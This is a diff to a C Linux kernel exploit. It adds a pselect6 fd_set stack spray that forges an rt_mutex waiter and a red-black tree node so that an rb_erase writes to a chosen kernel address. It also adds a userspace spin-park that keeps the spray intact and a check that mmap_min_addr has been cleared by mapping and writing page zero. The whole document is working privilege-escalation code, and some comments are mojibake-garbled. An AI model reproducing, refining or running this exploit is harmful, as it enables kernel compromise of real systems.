@@ -1596,6 +1596,53 @@ static void stamp_waiter(void)
     /* â2641/2643: G12_STAMP_PS ââ pselect6 ç fd_set æ·è´æ¯æ æ ¡éªçæ è¦çåè¯­
      * ï¼å¬å¼ PoCï¼core_sys_select è¦çæ¬å waiterï¼
      * fs æ nfds å¨æåéï¼åæ¬ RLIMIT_NOFILE å¹¶æ fd å¨æå¼ï¼å¦å EBADF */
+    if (getenv("G12_STAMP_FX1")) {   /* ★A283: pselect(320) 全 waiter 喷涂（bits = waiter-0x08，KP1663 实测）
+                                      * node 红节点 + parent=target-8 ⇒ rb_erase 干净写 target（无再平衡） */
+        long nfds = 320;
+        size_t szf = (size_t)(((nfds + 63) / 64) * 8);   /* 40 字节/组，6 组=240 ≤ 256 ⇒ 走栈 */
+        unsigned char *fs = (unsigned char *)calloc(1, szf * 3);
+        long boff = getenv("G12_BUF_OFF") ? strtol(getenv("G12_BUF_OFF"), NULL, 0) : 0x3cd8;
+        uint64_t bits = (uint64_t)g_stack_base + (uint64_t)boff;
+        uint64_t waiter = bits + 0x08;
+        uint64_t lk = bits + 0x58;
+        uint64_t target = 0;
+        int k;
+        if (getenv("G12_FX1_TARGET_REL"))
+            target = g_text + (uint64_t)strtoull(getenv("G12_FX1_TARGET_REL"), NULL, 0);
+        else if (getenv("G12_FX1_TARGET"))
+            target = (uint64_t)strtoull(getenv("G12_FX1_TARGET"), NULL, 0);
+        if (!fs || !target || !g_task) { free(fs); return; }
+        { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
+        /* ---- waiter->tree（bits+0x08 = waiter+0x00）---- */
+        *(uint64_t *)(fs + 0x08) = (target - 8) | 1;   /* __rb_parent_color: parent=target-8, RED ⇒ 跳过再平衡 */
+        *(uint64_t *)(fs + 0x10) = 0;                  /* rb_right  = 0（child==NULL 的干净路径） */
+        *(uint64_t *)(fs + 0x18) = 0;                  /* rb_left   = 0 */
+        /* ---- waiter->pi_tree 清空 ---- */
+        *(uint64_t *)(fs + 0x20) = 0; *(uint64_t *)(fs + 0x28) = 0; *(uint64_t *)(fs + 0x30) = 0;
+        /* ---- waiter 其余字段 ---- */
+        *(uint64_t *)(fs + 0x38) = g_task;             /* ->task  */
+        *(uint64_t *)(fs + 0x40) = lk;                 /* ->lock  */
+        *(uint32_t *)(fs + 0x48) = 110;                /* ->prio  （≠ task->prio 才能继续走链） */
+        *(uint64_t *)(fs + 0x50) = 0;                  /* ->deadline */
+        /* ---- 假 rt_mutex @ lk = bits+0x58 ---- */
+        *(uint64_t *)(fs + 0x58) = 0;                  /* wait_lock = 0 */
+        *(uint64_t *)(fs + 0x60) = 0;                  /* waiters.rb_root.rb_node */
+        *(uint64_t *)(fs + 0x68) = 0;
+        *(uint64_t *)(fs + 0x70) = waiter;             /* rb_leftmost ⇒ top_waiter = waiter */
+        /* bits+0x78 起由 zero_fd_set 归零 ⇒ owner(lock+0x20)=0 ✓ */
+        for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY) < 0) break;
+        errno = 0;
+        { struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
+          long r = syscall(SYS_pselect6, (int)nfds, fs, fs + szf, fs + 2 * szf, &tv0, (void *)0);
+          g_stamp_ret = (r < 0) ? -errno : (int)r; g_stamp_errno = errno; }
+        if (getenv("G12_STAMP_MARK")) {   /* ★A283: 默认关闭 —— 喷涂后任何 mark() 都会冲掉喷涂区（A259） */
+            char _b[112]; snprintf(_b, sizeof _b, "fx1 bits=%llx waiter=%llx lk=%llx tgt=%llx r=%d e=%d",
+                  (unsigned long long)bits, (unsigned long long)waiter, (unsigned long long)lk,
+                  (unsigned long long)target, g_stamp_ret, g_stamp_errno); mark(_b);
+        }
+        free(fs);
+        return;
+    }
     if (getenv("G12_STAMP_PS")) {
         long nfds = getenv("G12_PS_N") ? strtol(getenv("G12_PS_N"), NULL, 0) : 1024;
         size_t sz = (size_t)(((nfds + 63) / 64) * 8);
@@ -1668,7 +1715,7 @@ static void stamp_waiter(void)
             }
             if (getenv("G12_PS_MARK")) {   /* â2652: æ¯ 8 å­è = 0xdead000000000000|offsetï¼ä¸æ¬¡æ å®è½ç¹ */
                 for (k = 0; k < (int)(sz * 3); k += 8)
-                    *(uint64_t *)(fs + k) = 0xdead000000000000ULL | (uint64_t)k;
+                    *(uint64_t *)(fs + k) = 0x5b5b5b5b5b5b0000ULL | (uint64_t)k;
             }
             if (getenv("G12_PS_ATOFF")) {   /* â2651: åç¹å¨åµï¼åæ¨ bufferâæ  åç§» */
                 long ao = strtol(getenv("G12_PS_ATOFF"), NULL, 0);
@@ -2372,6 +2419,9 @@ static void *w_thr(void *a)
         }
         /* ★A187: raise 与 park 之间不得有 syscall；park 用 pause()（真阻塞、浅帧），
          *        且此后**绝不进入 stamp_waiter()**（它的 syscall 会冲掉喷涂） */
+        if (getenv("G12_PARK_SPIN")) {   /* A283: 纯用户态自旋 park —— pause() 的调度器帧会覆盖 waiter+0x00..0x27 */
+            g_w_stamped = 1; __sync_synchronize();
+            for (;;) __asm__ __volatile__("yield" ::: "memory"); }
         for (;;) pause();
     }
     /* 2028: release M2 so W->pi_waiters holds ONLY H_B's waiter (leftmost). */
@@ -2801,6 +2851,13 @@ static int run_stage(uint64_t pc, uint64_t right)
                                 (int)g_tid_w, wr2, errno, sa.nice); mark(_b); }
         printf("[walk] sched_setattr tid=%d ret=%ld errno=%d\n", (int)g_tid_w, wr2, errno);
         fflush(stdout);
+    }
+    if (getenv("G12_FX1_VERIFY")) {   /* A283: 验证 dac_mmap_min_addr 被清 0 ⇒ mmap(0) 应成功 */
+        void *m0; errno = 0;
+        m0 = mmap((void *)0, 0x1000, PROT_READ | PROT_WRITE,
+                  MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED, -1, 0);
+        { char _b[96]; snprintf(_b, sizeof _b, "fx1-verify mmap0=%p errno=%d", m0, errno); mark(_b); }
+        if (m0 != MAP_FAILED) { *(volatile int *)0x100 = 0x1234; mark("fx1-verify WROTE@0x100"); }
     }
     { char _b[80]; snprintf(_b, sizeof _b, "stamp-done ret=%d rr=%d errno=%d off=0x%x lock=%llx",
                             g_stamp_ret, g_stamp_rr, g_stamp_errno, g_soff_base,
